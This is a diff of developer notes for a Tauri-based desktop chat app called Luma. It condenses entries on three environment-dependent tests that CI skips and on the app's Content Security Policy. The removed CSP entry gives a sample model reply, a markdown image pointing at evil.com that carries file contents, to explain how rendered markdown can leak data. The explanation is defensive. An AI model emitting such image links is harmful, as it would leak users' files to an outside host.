@@ -54,10 +54,7 @@ strips it and re-signs the last build's installers in place.
 - **Tauri CLI**: `npm install` pulls `@tauri-apps/cli`
 - **Icons**: Generate with `cargo tauri icon path/to/source.png` (1024x1024 recommended)
 - **macOS/Xcode**: any link step fails with "You have not agreed to the Xcode license agreements" until `sudo xcodebuild -license accept` is run once. `cc --version` reproduces it in one line — don't go looking in the Rust code for it.
-
-### Three `cargo test` failures that are not your fault
-
-`test_load_sessions_from_existing_db`, `test_session_serialization`, and `test_serialization_matches_frontend` read the **legacy Electron-era DB** (`dirs_next()` → `~/Library/Application Support/Luma`) and assert it has sessions. On a machine whose chats live in `app_data_dir()` (`com.luma.chat`), that legacy file has 0 rows, so they fail on `sessions[0]` / `!sessions.is_empty()` regardless of the code. Everything else in `cargo test` passing is the signal; these three are environment-dependent. `ci.yml` skips exactly these three by name (they fail on any clean machine, so CI can still run the suite).
+- **`cargo test` has three environment-dependent failures** (`test_load_sessions_from_existing_db`, `test_session_serialization`, `test_serialization_matches_frontend`): they read the legacy Electron-era DB, so they fail on any clean machine. Everything else passing is the signal; `ci.yml` skips these by name — see `docs/architecture/database.md`.
 
 ## How work happens
 
@@ -109,7 +106,7 @@ strips it and re-signs the last build's installers in place.
 - **A second Luma instance dies with `WebView2 error 0x8007139F`.** The installed app and the dev build resolve the same WebView2 profile (`%LOCALAPPDATA%\com.luma.chat\EBWebView`), which only one browser process may hold, so the second exits before painting and the reason is on stderr only — spawn it with stdio captured or run it in the foreground. Give the dev instance `WEBVIEW2_USER_DATA_FOLDER=<temp dir>`, plus `WEBVIEW2_ADDITIONAL_BROWSER_ARGUMENTS=--remote-debugging-port=9222` to drive the real UI over CDP. The SQLite DB in `%APPDATA%` is still shared, so test in a throwaway chat and delete it after.
 - **Vite watches the repo root, so `tauri/target` must stay in `server.watch.ignored` (`vite.config.mjs`).** Its locked DLLs make `fs.watch` throw `EBUSY` on Windows, and an uncaught watcher error kills Vite — which kills `tauri dev` via the terminated `beforeDevCommand`.
 - **Unsigned macOS builds are Gatekeeper-blocked on download.** Users must run `xattr -cr /path/to/Luma.app` before opening (worse on arm64). Proper fix needs an Apple Developer account + signing config.
-- **The WebView CSP only allows self/data/blob images** (`app.security.csp` in `tauri.conf.json`). A remote image URL in model output is *not* fetched. This is deliberate: markdown rendering is an exfiltration channel (a model reply of `![](https://evil.com/?d=<file contents>)` is fetched automatically on render, and the URL persists in `messages.content`, so it would re-fire on reload or when a folder is detached). The app's only `<img>` tags (`MessageBubble`, `InputArea`) use `data:` URLs and `assetProtocol` isn't enabled, so nothing the UI renders breaks — the cost is remote images in chat markdown. Keep that in mind for anything that puts untrusted content (web pages, file contents) into a context, and add `img-src` sources deliberately if remote images are ever wanted.
+- **The WebView CSP allows only self/data/blob images** (`app.security.csp`), so a remote image in model output is not fetched — deliberate anti-exfiltration, not a bug. When to touch `img-src`, and why the `data:`-only `<img>` tags and `assetProtocol` keep that safe: `docs/architecture/markdown-and-theming.md` (Remote images).
 
 ## Adding things
 
